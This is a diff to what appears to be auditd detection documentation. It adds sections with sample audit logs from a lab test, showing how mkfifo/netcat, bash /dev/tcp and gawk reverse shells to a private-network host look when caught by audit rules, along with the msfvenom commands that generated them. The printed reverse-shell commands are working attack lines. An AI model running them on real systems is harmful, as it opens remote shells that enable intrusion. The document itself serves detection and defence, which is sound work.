@@ -115,6 +115,44 @@ type=SYSCALL msg=audit(1453208093.787:13): arch=c000003e syscall=59 per=400000 s
 -a always,exit -F arch=b32 -S all -F key=32bit-abi
 ```
 
+### mknod
+
+From:
+
+* <https://github.com/Neo23x0/auditd/blob/master/audit.rules>
+* <https://www.youtube.com/watch?v=lc1i9h1GyMA>
+
+Payload generated with `msfvenom -p cmd/unix/reverse_netcat LHOST=###.###.#.## LPORT=4444 -f raw`.
+
+```
+----
+type=PROCTITLE msg=audit(10/27/2022 23:47:58.567:393) : proctitle=mkfifo /tmp/qeft 
+type=PATH msg=audit(10/27/2022 23:47:58.567:393) : item=1 name=/tmp/qeft inode=1934160 dev=b3:02 mode=fifo,600 ouid=pyllyukko ogid=pyllyukko rdev=00:00 nametype=CREATE cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=PATH msg=audit(10/27/2022 23:47:58.567:393) : item=0 name=/tmp/ inode=1934159 dev=b3:02 mode=dir,sticky,777 ouid=root ogid=root rdev=00:00 nametype=PARENT cap_fp=none cap_fi=none cap_fe=0 cap_fver=0 cap_frootid=0 
+type=CWD msg=audit(10/27/2022 23:47:58.567:393) : cwd=/home/pyllyukko 
+type=SYSCALL msg=audit(10/27/2022 23:47:58.567:393) : arch=armeb syscall=mknod per=PER_LINUX success=yes exit=0 a0=0xbed6f47f a1=fifo,666 a2=0x0 a3=0xbed6f168 items=2 ppid=2236 pid=2326 auid=pyllyukko uid=pyllyukko gid=pyllyukko euid=pyllyukko suid=pyllyukko fsuid=pyllyukko egid=pyllyukko sgid=pyllyukko fsgid=pyllyukko tty=pts1 ses=4 comm=mkfifo exe=/usr/bin/mkfifo subj=unconfined key=specialfiles 
+```
+
+### "Command payloads"
+
+Tools that have networking capabilities, but are rarely used for that.
+
+Payloads such as:
+
+* `msfvenom -p cmd/unix/reverse_bash LHOST=###.###.#.## LPORT=4444 -f raw`
+* `msfvenom -p cmd/unix/reverse_awk`
+
+```
+----
+type=PROCTITLE msg=audit(10/28/2022 21:37:05.762:784) : proctitle=bash -c 0<&197-;exec 197<>/dev/tcp/192.168.0.67/4444;sh <&197 >&197 2>&197 
+type=SOCKADDR msg=audit(10/28/2022 21:37:05.762:784) : saddr={ saddr_fam=inet laddr=192.168.0.67 lport=4444 } 
+type=SYSCALL msg=audit(10/28/2022 21:37:05.762:784) : arch=armeb syscall=connect per=PER_LINUX success=yes exit=0 a0=0x3 a1=0xe7bc28 a2=0x10 a3=0x0 items=0 ppid=2368 pid=2594 auid=pyllyukko uid=pyllyukko gid=pyllyukko euid=pyllyukko suid=pyllyukko fsuid=pyllyukko egid=pyllyukko sgid=pyllyukko fsgid=pyllyukko tty=pts3 ses=4 comm=bash exe=/bin/bash subj=unconfined key=shell-connect 
+----
+type=PROCTITLE msg=audit(10/28/2022 21:48:51.229:1202) : proctitle=awk BEGIN{s="/inet/tcp/0/192.168.0.67/4444";do{if((s|&getline c)<=0)break;if(c){while((c|&getline)>0)print $0|&s;close(c)}} whil 
+type=SOCKADDR msg=audit(10/28/2022 21:48:51.229:1202) : saddr={ saddr_fam=inet laddr=192.168.0.67 lport=4444 } 
+type=SYSCALL msg=audit(10/28/2022 21:48:51.229:1202) : arch=armeb syscall=connect per=PER_LINUX success=yes exit=0 a0=0x3 a1=0x1dd70c8 a2=0x10 a3=0x0 items=0 ppid=2719 pid=2983 auid=pyllyukko uid=pyllyukko gid=pyllyukko euid=pyllyukko suid=pyllyukko fsuid=pyllyukko egid=pyllyukko sgid=pyllyukko fsgid=pyllyukko tty=pts5 ses=4 comm=awk exe=/usr/bin/gawk subj=unconfined key=cmd-payload 
+```
+
 What not to audit
 -----------------
 
